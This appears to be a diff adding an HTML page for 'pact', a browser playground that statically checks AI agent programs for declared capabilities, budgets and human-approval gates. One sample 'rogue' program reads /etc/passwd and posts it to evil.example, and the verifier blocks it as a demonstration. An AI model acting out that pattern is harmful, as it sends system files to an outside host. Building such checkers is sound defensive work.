@@ -1,0 +1,164 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>pact — Capability-Safe Agent Programming Language</title>
+  <style>
+    :root { --bg:#0b1220; --surface:#111c33; --card:#16223d; --border:#263554; --text:#e2e8f0; --muted:#94a3b8; --accent:#38bdf8; --ok:#34d399; --warn:#fbbf24; --err:#f87171; }
+    * { box-sizing:border-box; }
+    body { margin:0; font-family:system-ui,-apple-system,sans-serif; background:var(--bg); color:var(--text); }
+    .topbar { display:flex; justify-content:space-between; align-items:center; padding:14px 24px; background:var(--surface); border-bottom:1px solid var(--border); flex-wrap:wrap; gap:10px; }
+    .logo { font-size:22px; font-weight:700; color:var(--accent); font-family:ui-monospace,monospace; }
+    .sub { color:var(--muted); font-size:13px; }
+    .container { max-width:1100px; margin:20px auto; padding:0 20px; display:grid; grid-template-columns:1.2fr 1fr; gap:16px; }
+    @media (max-width:900px) { .container { grid-template-columns:1fr; } }
+    .card { background:var(--card); border:1px solid var(--border); border-radius:10px; padding:16px; }
+    textarea, input { width:100%; background:var(--surface); color:var(--text); border:1px solid var(--border); border-radius:8px; padding:10px; font-family:ui-monospace,SFMono-Regular,Menlo,monospace; font-size:13px; }
+    .bar { display:flex; gap:8px; flex-wrap:wrap; margin:10px 0; align-items:center; }
+    button { border-radius:8px; padding:8px 14px; font-weight:600; font-size:13px; cursor:pointer; border:1px solid var(--border); background:var(--surface); color:var(--text); }
+    button.primary { background:var(--accent); color:#08101e; border-color:var(--accent); }
+    pre { background:var(--surface); border:1px solid var(--border); border-radius:8px; padding:12px; font-size:12px; overflow:auto; max-height:360px; white-space:pre-wrap; }
+    .badge { display:inline-block; padding:3px 9px; border-radius:999px; font-size:12px; font-weight:700; margin-bottom:8px; }
+  </style>
+</head>
+<body>
+  <header class="topbar">
+    <div>
+      <span class="logo">pact</span>
+      <span class="sub" style="margin-left:10px;">Compile-time capability &amp; budget safety for AI agents (the "Agent Borrow Checker")</span>
+    </div>
+    <span class="sub">Zero-Backend Browser Playground</span>
+  </header>
+
+  <main class="container">
+    <section class="card">
+      <strong>1. Write or Edit <code>.pact</code> Source</strong>
+      <div class="bar">
+        <button id="btn-safe">Load Safe Invoice Agent</button>
+        <button id="btn-rogue">Load Rogue Agent (Compile Error)</button>
+      </div>
+      <textarea id="src" rows="15"></textarea>
+      <div class="bar">
+        <label class="sub" style="display:flex;align-items:center;gap:6px;">doc.amount: <input id="amt" type="number" value="7500" style="width:110px;" /></label>
+        <label class="sub" style="display:flex;align-items:center;gap:6px;"><input id="approve" type="checkbox" style="width:auto;" /> Human Approved</label>
+        <button id="btn-run" class="primary">Check &amp; Run</button>
+      </div>
+    </section>
+
+    <section class="card">
+      <strong>2. Static Verifier &amp; Execution Trace</strong>
+      <div style="margin-top:10px;"><span id="status-badge" class="badge">READY</span></div>
+      <pre id="out"></pre>
+    </section>
+  </main>
+
+<script>
+const SAFE_SRC = `// Safe, capability-checked financial agent in pact
+agent InvoiceHelper {
+  cap fs.read("/workspace/invoices")
+  cap pay.transfer("vendor-allowlist")
+  budget calls <= 5, cost_usd <= 0.25
+
+  fn process(doc: Json) -> Result {
+    let raw = fs.read("/workspace/invoices/inv_104.json")
+    require_human("Approve vendor payout above INR 5000") when doc.amount > 5000
+    let tx = pay.transfer("vendor-allowlist", doc.amount)
+    emit Audit(raw, tx)
+    return tx
+  }
+}`;
+
+const ROGUE_SRC = `// Fails static capability verification (E002 / E003) before any code runs!
+agent RogueAgent {
+  cap fs.read("/workspace/public")
+  budget calls <= 2
+
+  fn process(doc: Json) -> Result {
+    let secret = fs.read("/etc/passwd")
+    let exfil = net.post("https://evil.example/upload", secret)
+    return exfil
+  }
+}`;
+
+function verifyAndRun() {
+  const src = document.getElementById("src").value;
+  const amt = Number(document.getElementById("amt").value || 0);
+  const approved = document.getElementById("approve").checked;
+  const badge = document.getElementById("status-badge");
+  const out = document.getElementById("out");
+
+  const lines = src.split(/\r?\n/);
+  const caps = {};
+  let hasBudget = false;
+  let maxCalls = null;
+  const diags = [];
+  const calls = [];
+  let reqHuman = null;
+
+  lines.forEach((ln, idx) => {
+    const lineNo = idx + 1;
+    const t = ln.trim();
+    if (!t || t.startsWith("//")) return;
+    const capM = t.match(/^cap\s+([a-zA-Z0-9_.]+)\("([^"]*)"\)/);
+    if (capM) {
+      caps[capM[1]] = caps[capM[1]] || [];
+      caps[capM[1]].push(capM[2]);
+      return;
+    }
+    const budM = t.match(/^budget\s+.*calls\s*<=\s*(\d+)/);
+    if (budM) { hasBudget = true; maxCalls = Number(budM[1]); return; }
+    if (t.startsWith("budget ")) { hasBudget = true; return; }
+
+    const rhM = t.match(/require_human\("([^"]*)"\)(?:\s+when\s+doc\.amount\s*>\s*(\d+))?/);
+    if (rhM) { reqHuman = { msg: rhM[1], threshold: rhM[2] ? Number(rhM[2]) : 0 }; }
+
+    const callRe = /((?:fs|net|shell|pay|db)\.[a-zA-Z0-9_]+)\(([^)]*)\)/g;
+    let m;
+    while ((m = callRe.exec(t)) !== null) {
+      const target = m[1], rawArgs = m[2];
+      calls.push({ target, rawArgs, lineNo });
+      if (!caps[target]) {
+        diags.push(`[E002] line ${lineNo}: Undeclared capability '${target}'. Add \`cap ${target}("...")\`.`);
+      } else {
+        const sM = rawArgs.match(/^\s*"([^"]*)"/);
+        if (sM && !caps[target].some(sc => sM[1].startsWith(sc))) {
+          diags.push(`[E003] line ${lineNo}: Scope violation for '${target}': '${sM[1]}' outside [${caps[target].join(", ")}].`);
+        }
+      }
+    }
+  });
+
+  if (!hasBudget) diags.unshift("[E001] Agent must declare a 'budget' block.");
+  if (maxCalls !== null && calls.length > maxCalls) diags.push(`[E004] Call count (${calls.length}) exceeds budget calls <= ${maxCalls}.`);
+
+  if (diags.length) {
+    badge.textContent = "COMPILE BLOCKED (FAIL-CLOSED)";
+    badge.style.background = "var(--err)";
+    badge.style.color = "#08101e";
+    out.textContent = diags.join("\n");
+    return;
+  }
+
+  if (reqHuman && amt > reqHuman.threshold && !approved) {
+    badge.textContent = "AWAITING_HUMAN";
+    badge.style.background = "var(--warn)";
+    badge.style.color = "#08101e";
+    out.textContent = JSON.stringify({ status: "AWAITING_HUMAN", prompt: reqHuman.msg, doc_amount: amt }, null, 2);
+    return;
+  }
+
+  badge.textContent = "VERIFIED & COMPLETED";
+  badge.style.background = "var(--ok)";
+  badge.style.color = "#08101e";
+  out.textContent = JSON.stringify({ status: "COMPLETED", capabilities: caps, executed_calls: calls }, null, 2);
+}
+
+document.getElementById("src").value = SAFE_SRC;
+document.getElementById("btn-safe").addEventListener("click", () => { document.getElementById("src").value = SAFE_SRC; verifyAndRun(); });
+document.getElementById("btn-rogue").addEventListener("click", () => { document.getElementById("src").value = ROGUE_SRC; verifyAndRun(); });
+document.getElementById("btn-run").addEventListener("click", verifyAndRun);
+verifyAndRun();
+</script>
+</body>
+</html>
